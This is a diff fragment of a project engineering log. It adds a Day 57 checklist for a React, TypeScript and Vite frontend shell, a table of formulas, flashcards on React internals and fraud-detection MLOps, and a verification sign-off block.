+1. **Verify Host Toolchain:** Confirm Node.js `>= 22` (`v24.14.0` installed) & npm `>= 10` (`11.9.0` installed).
+2. **Declare `frontend/package.json`:** Pin `react@^19.3.1`, `react-dom@^19.3.1`, `vite@^8.4.5`, `@vitejs/plugin-react@^6.4.0`, `typescript@^7.1.2`, `vitest@^5.1.2`, `jsdom@^31.3.0`, `@testing-library/*`, and `"type": "module"`.
+3. **Install & Audit Lockfile (`npm install`):** Resolves `99` deterministic packages into `node_modules/` + `package-lock.json` with `0` vulnerabilities.
+4. **Configure Composite Strict TypeScript (`tsconfig.json`, `tsconfig.app.json`, `tsconfig.node.json`):** Isolate DOM browser globals (`app`) from Node config types (`node`), enable `strict: true`, `noUncheckedIndexedAccess`, `verbatimModuleSyntax`, `erasableSyntaxOnly`, and `@/*` path aliases (*without* deprecated TS7 `baseUrl`).
+5. **Configure Vite 8 + Reverse Proxies + Vitest (`vite.config.ts`):** Register `@vitejs/plugin-react`, `@` path alias, `server.proxy` (`/api/gateway -> :8080`, `/api/fraud -> :8090`, `/ws -> ws://:8080`), `manualChunks` (`react-vendor`), and JSDOM test harness.
+6. **Create Single-Root `index.html` & Ambient `src/vite-env.d.ts`:** Define `<div id="root"></div>`, inline SVG icon (`0` missing requests), and typed `VITE_*` variables.
+7. **Define Immutable Domain Types & Config (`src/types/shell.ts`, `src/config/environment.ts`):** Freeze `ShellViewMode`, `ShellDensity`, `ShellEnvironmentConfig`, and zero-mock `PHASE5_CAPABILITY_SLOTS`.
+8. **Author FinTech Semantic CSS Tokens & Layout (`src/styles/tokens.css`, `src/styles/shell.css`):** Establish obsidian dark theme variables (`--nv-*`), WCAG `prefers-reduced-motion` guards, sticky glass header, and responsive grids.
+9. **Build Modular React 19 Shell Components (`src/components/*.tsx`):** Implement `ShellHeader`, `BlankWorkspaceCanvas`, `VirtualDomProbe`, & `ArchitectureBlueprintPane`.
+10. **Mount Root With `createRoot` & `<StrictMode>` (`src/App.tsx`, `src/main.tsx`):** Compose declarative views cleanly behind `StrictMode` purity verification.
+11. **Write Automated JSDOM + Reference-Identity Tests (`tests/setup.ts`, `tests/App.test.tsx`):** Prove all `5` accessibility, Virtual DOM diffing (`toBe(headerBefore)`), density, & config invariants.
+12. **Automate Cross-Platform 4-Stage CI Verification (`scripts/frontend/verify_day57_react.{ps1,sh}`):** Chain `npm run typecheck` -> `npm run test` -> `npm run build` -> live HTTP ESM server probe on `:15173` (`DAY_57_REACT_VITE_SHELL_VERIFIED`).
+
+---
+
+## 56. Master Phase 5 Quantitative Mathematics, Big-O Complexity & Formula Quick-Reference Compendium
+
+| Domain | Mathematical Relationship / Bound | Observed NOVARIS Value / Guarantee |
+| :--- | :--- | :--- |
+| **UI State Mapping** | $T = f(s), \quad f : \mathcal{S} \to \mathcal{T}_{\text{virtual}}$ | Single source of truth replaces $\mathcal{O}(\|\mathcal{S}\|^2)$ imperative mutation edges |
+| **Exact vs Fiber Tree Diff** | $\mathcal{O}(n^3)$ Tai / Zhang-Shasha $\longrightarrow$ **$\mathcal{O}(n)$ React Heuristic** | `$640,000\times$` speedup at `n = 800` DOM nodes (`< 0.15ms` on Day 57's `48` nodes) |
+| **Keyed List Matching** | Naive scan $\mathcal{O}(m^2)$ $\longrightarrow$ Hash-keyed bijection **$\mathcal{O}(m)$** | Prepending 1 live payment row inserts cleanly without touching siblings |
+| **Frame Latency Budget** | $\Delta t_{60} = 16.67\text{ ms}$, $\quad \Delta t_{120} = 8.33\text{ ms}$ | Day 57 Fiber reconciliation uses `< 2%` of a `120 Hz` monitor budget |
+| **Vite ESM Cold Start** | Webpack $\Theta(M)$ total modules $\longrightarrow$ Vite **$\mathcal{O}(R)$** active route | **`396 ms`** live dev startup regardless of total repository size |
+| **Vendor Chunk Cache Ratio** | $\frac{67.92}{67.92 + 4.58} = \mathbf{93.68\%}$ stable bytes across deploys | **`195 ms`** production build; app code updates transmit `4.58 kB` gzipped! |
+| **TypeScript Sum / Product** | $\|A \mid B\| = \|A\| + \|B\|$, $\quad \|A \times B\| = \|A\| \cdot \|B\|$ | `'canvas' \| 'vdom-probe' \| 'blueprint'` ($3$) $\times$ Density ($2$) = `$6$` valid states |
+| **3-Band Decision Policy** | $\sigma(z) = (1 + e^{-z})^{-1}$; `<30 CLEARED \| 30-69 REVIEW \| >=70 DECLINED` | Identical logic in Python `fraud-ml` & TypeScript `VirtualDomProbe` |
+| **SHAP Efficiency Axiom** | $\phi_0 + \sum_{j=1}^{37} \phi_j(x) = z(x)$ | Explains every flagged `REVIEW` transaction completely in Day 61 UI (`1.51e-14` err) |
+| **Streaming Tail Quantile** | $P_q = L_{(\lfloor r \rfloor)} + (r - \lfloor r \rfloor)(L_{(\lceil r \rceil)} - L_{(\lfloor r \rfloor)})$ | Live Day 60 ECharts tracks truthful $P_{99}$ vs misleading mean latency |
+| **Evidently Covariate PSI** | $\text{PSI} = \sum_{b=1}^{B} (p_b^{\text{live}} - p_b^{\text{ref}})\ln(p_b^{\text{live}} / p_b^{\text{ref}})$ | Severe drift trigger `PSI >= 0.25` kicks off Day 66/69 automated retraining! |
+| **Kolmogorov-Smirnov Drift** | $D_{\text{KS}} = \sup_x \|F_{\text{live}}(x) - F_{\text{ref}}(x)\|$ | Distribution-free test (`p < 0.05`) alerting covariate & prediction shift |
+
+---
+
+## 57. Extended Phase 5 Flashcards (`F6–F25`) Across Frontend Systems, Data Science & Closed-Loop MLOps
+
+| Card | Prompt | Verified Technical Answer |
+| :---: | :--- | :--- |
+| **F6** | Why does JSX compile to `_jsx(...)` calls with a `Symbol` `$$typeof`? | Prevents raw JSON strings injected via compromised APIs from impersonating forged React DOM elements (defense against XSS forgery). |
+| **F7** | Why must Hooks NEVER sit inside `if` branches or loops? | React stores hooks in a positional linked list (`memoizedState`) on the Fiber node; conditional calls shift indices and corrupt state! |
+| **F8** | What does `WorkInProgress.alternate` achieve in React Fiber? | Double buffering: computes the next Virtual DOM off-screen before flipping `root.current` atomically during Commit Phase. |
+| **F9** | What happens when TypeScript has `"verbatimModuleSyntax": true`? | `import type` statements vanish completely at emit (`0` runtime circular dependency edges and `0` emitted JS bytes). |
+| **F10** | Why did we delete `"baseUrl": "."` in `tsconfig.app.json`? | TypeScript `7.1.2` removed `baseUrl` (`error TS5102`); `"paths": { "@/*": ["./src/*"] }` resolves cleanly relative to config location. |
+| **F11** | Why bind Vite explicitly to `127.0.0.1` instead of `localhost` on Windows? | Eliminates IPv6 (`::1`) vs IPv4 loopback fallback connection latency/refusals during PowerShell & automated browser probes. |
+| **F12** | How does V8's Nursery Scavenger handle React render allocations? | Reclaims ~90% of short-lived JSX blueprint objects in `~1 ms` semi-space flips without forcing major Old-Space pauses. |
+| **F13** | How will Day 59 prevent `useEffect` WebSocket leaks on rapid tab switching? | Returning cleanup `() => ws.close()`, verified locally on every dev boot by Day 57's `<StrictMode>` double mount! |
+| **F14** | Why use `HTML5 <canvas>` (`Apache ECharts`) over `<svg>` on Day 60? | Avoids creating/mutating thousands of heavy SVG DOM nodes during high-TPS throughput & P99 telemetry streaming. |
+| **F15** | How does `VirtualDomProbe` prevent `score=89` / `band='CLEARED'` drift? | Derives `bandForScore(probe.simulatedRiskScore)` purely during render instead of storing duplicate synchronized `useState`. |
+| **F16** | Why keep financial amounts as `amount_cents: int` in React & Go? | Eliminates IEEE-754 floating-point penny rounding errors (`19.99 + 0.01 = 19.999999999999996`). |
+| **F17** | How do Day 58's TailwindCSS utilities link cleanly into Day 57's CSS? | Day 57's `--nv-*` semantic CSS Custom Properties in `tokens.css` map directly into Tailwind `@theme` & Shadcn CSS variables. |
+| **F18** | Contrast `useState` Client State vs `TanStack Query` Server State (`Day 64`). | `useState` owns local browser toggles (`density`, `activeView`); `TanStack Query` caches, dedupes, retries & invalidates remote backend state. |
+| **F19** | Why does fraud ML suffer without Day 61's Analyst Triage UI? | Chargebacks take `30–90` days (`label delay`), blinding retraining DAGs; analyst verdicts supply same-day verified ground truth! |
+| **F20** | What distinguishes Covariate Drift from Concept Drift (`Day 68`)? | Covariate drift shifts input distribution $P(X)$ (`holiday spend`); Concept drift changes fraud meaning $P(Y \mid X)$ (`new fraud tactic`). |
+| **F21** | What does `PSI >= 0.25` mean in Evidently AI (`Day 68`)? | Severe feature distribution divergence requiring automated Airflow retraining (`Day 66`) + human investigation. |
+| **F22** | Why must an Airflow pipeline ALWAYS be a DAG (no cycles)? | Acyclicity guarantees topological sort order & finite pipeline execution without infinite circular deadlocks. |
+| **F23** | What prevents corrupted candidate models from reaching production (`Days 67 & 69`)? | MLflow Champion-vs-Challenger gates enforce `PR-AUC`, `<= 1e-5` ONNX parity & `< 12ms` latency before stage promotion! |
+| **F24** | Why NEVER store raw card PANs or CVVs inside React state or `localStorage`? | Enforces PCI-DSS scope minimization (`only masked/UUID identifiers enter the browser DOM or logs`). |
+| **F25** | Exact 4-stage proof printed by `.\scripts\frontend\verify_day57_react.ps1`? | **`DAY_57_REACT_VITE_SHELL_VERIFIED`** (`tsc 0 errors` + `Vitest 5/5` + `Vite build` + live HTTP `200` on `/`, `/@vite/client`, `/src/main.tsx`, `/src/App.tsx`). |
+
+---
+
+## 58. Final Comprehensive Day 57 Sign-Off & Weeks 9–10 Execution Readiness Matrix
+
+```text
+================================================================================
+   NOVARIS — DAY 57 MASTER VERIFICATION & CURRICULUM COMPLETION CERTIFICATE
+================================================================================
+   Deliverable Track   : Phase 5 (Frontend + MLOps) — Week 9, Day 57
+   Objective           : Stand up React 19 + TypeScript + Vite Operations Shell
+   Files Delivered     : package.json, lockfile, 3x tsconfig, vite.config.ts,
+                         index.html, vite-env.d.ts, types/shell.ts, config/,
+                         tokens.css, shell.css, 4x Components, App.tsx, main.tsx,
+                         tests/{setup.ts, App.test.tsx}, 2x verify scripts,
+                         7x styled frontend/ & scripts/ READMEs, + Action Log
+   Verification Proof  : tsc -b --noEmit        -> 0 errors (strict TS 7.1.2)
+                         vitest run           -> 5 / 5 PASSED (176ms)
+                         vite build           -> 22 modules in 195ms
+                         Live HTTP ESM Probe  -> GET /, client, main, App = 200 OK
+   Documentation Depth : Complete Zero-to-Principal Day 57 + All Phase 5 Stacks
+                         (React, TS, Vite, Vitest, Tailwind, Shadcn, WS, ECharts,
+                          TanStack Query, Airflow, MLflow, Evidently + FinTech)
+   Status Seal         : DAY_57_REACT_VITE_SHELL_VERIFIED (Ready for Day 58!)
+================================================================================
+```
+
+---
+
 <div align="center">
 
 <!-- Bottom Banner -->
@@ -2537,7 +3342,7 @@ For complete transparency and beginner study, below is the full [`frontend/src/s
 </p>
 
 <p align="center">
-  <strong>NOVARIS Engineering Action Log • Day 57 (React 19 + TypeScript + Vite Blank Shell Verified + Full Phase 5 Stack Encyclopedia) • Maintained by <a href="https://github.com/charan21042005">Tokachichu Sri Charan</a></strong>
+  <strong>NOVARIS Engineering Action Log • Day 57 (Complete React 19 + TS 7 + Vite 8 + Full Phase 5 Tech & ML Theory Encyclopedia) • Maintained by <a href="https://github.com/charan21042005">Tokachichu Sri Charan</a></strong>
 </p>
 
 </div>
